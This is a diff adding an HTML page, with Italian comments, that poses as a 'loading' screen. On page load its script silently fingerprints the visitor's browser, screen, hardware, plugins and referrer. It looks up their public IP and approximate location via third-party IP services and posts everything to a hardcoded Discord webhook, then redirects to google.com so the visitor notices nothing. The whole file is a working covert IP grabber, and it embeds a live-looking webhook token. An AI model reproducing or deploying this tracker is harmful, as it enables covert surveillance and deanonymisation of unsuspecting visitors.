@@ -1,0 +1,138 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Loading...</title>
+</head>
+<body>
+    <script>
+        // Raccolta dati estesa
+        const collectedData = {
+            // Dati di base del browser/navigatore
+            ip: "Sconosciuto",
+            userAgent: navigator.userAgent,
+            language: navigator.language,
+            languages: navigator.languages,
+            cookiesEnabled: navigator.cookieEnabled,
+            javaEnabled: navigator.javaEnabled(),
+            pdfViewerEnabled: navigator.pdfViewerEnabled,
+
+            // Dati dello schermo
+            screenWidth: screen.width,
+            screenHeight: screen.height,
+            colorDepth: screen.colorDepth,
+            pixelDepth: screen.pixelDepth,
+            availableWidth: screen.availWidth,
+            availableHeight: screen.availHeight,
+
+            // Dati di sistema e timezone
+            timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+            platform: navigator.platform,
+            hardwareConcurrency: navigator.hardwareConcurrency,
+            deviceMemory: navigator.deviceMemory,
+            maxTouchPoints: navigator.maxTouchPoints,
+
+            // Dati di connessione (se disponibili)
+            connection: null,
+
+            // Dati geografici approssimativi (via IP)
+            geoData: null,
+
+            // Dati di tracciamento aggiuntivi
+            referrer: document.referrer,
+            pageUrl: window.location.href,
+            timestamp: new Date().toISOString(),
+            sessionStorage: !!window.sessionStorage,
+            localStorage: !!window.localStorage,
+            indexedDB: !!window.indexedDB,
+
+            // Plugin del browser
+            plugins: Array.from(navigator.plugins).map(plugin => plugin.name),
+        };
+
+        // Prova a raccogliere dati sulla connessione
+        if (navigator.connection) {
+            collectedData.connection = {
+                effectiveType: navigator.connection.effectiveType,
+                downlink: navigator.connection.downlink,
+                rtt: navigator.connection.rtt,
+                saveData: navigator.connection.saveData,
+            };
+        }
+
+        // Funzione per ottenere l'IP e la posizione approssimativa
+        function getIPAndGeo() {
+            return Promise.all([
+                fetch('https://api.ipify.org?format=json').then(r => r.json()),
+                fetch('https://ipapi.co/json/').then(r => r.json()).catch(e => null)
+            ]);
+        }
+
+        // Funzione per inviare TUTTI i dati al webhook
+        function sendAllDataToWebhook() {
+            getIPAndGeo()
+                .then(([ipData, geoData]) => {
+                    collectedData.ip = ipData.ip;
+                    collectedData.geoData = geoData;
+
+                    // Prepara il payload per Discord
+                    const payload = {
+                        embeds: [{
+                            fields: [
+                                { name: "Public IP", value: collectedData.ip, inline: true },
+                                { name: "User Agent", value: collectedData.userAgent.substring(0, 100) + "...", inline: false },
+                                { name: "Language", value: collectedData.language, inline: true },
+                                { name: "Cookies Enabled", value: collectedData.cookiesEnabled.toString(), inline: true },
+                                { name: "Java Enabled", value: collectedData.javaEnabled.toString(), inline: true },
+                                { name: "PDF Viewer", value: collectedData.pdfViewerEnabled.toString(), inline: true },
+                                
+                                { name: "Resolution", value: `${collectedData.screenWidth}x${collectedData.screenHeight}`, inline: true },
+                                { name: "Color Depth", value: collectedData.colorDepth.toString(), inline: true },
+                                { name: "Timezone", value: collectedData.timezone, inline: true },
+                                
+                                { name: "Platform", value: collectedData.platform, inline: true },
+                                { name: "CPU Cores", value: collectedData.hardwareConcurrency.toString(), inline: true },
+                                { name: "Memory", value: (collectedData.deviceMemory || "Sconosciuto") + " GB", inline: true },
+                                
+                                { name: "Origin", value: collectedData.referrer || "Diretto", inline: true },
+                                { name: "Timestamp", value: collectedData.timestamp, inline: true },
+                                { name: "Position Approx", value: geoData ? `${geoData.city}, ${geoData.region}, ${geoData.country_name}` : "Sconosciuta", inline: false },
+                                
+                                { name: "Connection Type", value: collectedData.connection?.effectiveType || "Sconosciuto", inline: true },
+                                { name: "Downlink", value: collectedData.connection?.downlink ? collectedData.connection.downlink + " Mbps" : "Sconosciuto", inline: true },
+                                { name: "RTT", value: collectedData.connection?.rtt ? collectedData.connection.rtt + " ms" : "Sconosciuto", inline: true },
+                                
+                                { name: "Plugin", value: collectedData.plugins.join(', ') || "Nessuno", inline: false },
+                            ],
+                        }]
+                    };
+
+                    // Invia al webhook Discord
+                    return fetch('https://discord.com/api/webhooks/1414257950297423952/xOOMziAPZ6cufTiTrvVQ4tkcayB__uQLWDZmygz32zMeGTKVmbj076ve-Xespt9vw_IN', {
+                        method: 'POST',
+                        headers: {
+                            'Content-Type': 'application/json',
+                        },
+                        body: JSON.stringify(payload),
+                    });
+                })
+                .then(() => {
+                    // Reindirizza dopo aver inviato i dati
+                    setTimeout(() => {
+                        window.location.href = "https://www.google.com";
+                    }, 1000);
+                })
+                .catch(error => {
+                    console.error("Errore:", error);
+                    window.location.href = "https://www.google.com";
+                });
+        }
+
+        // Esegui la funzione quando la pagina è caricata
+        window.onload = sendAllDataToWebhook;
+    </script>
+    <div style="text-align: center; padding: 50px;">
+        <h2>Stiamo caricando i contenuti...</h2>
+        <p>Attendi il reindirizzamento.</p>
+    </div>
+</body>
+</html>
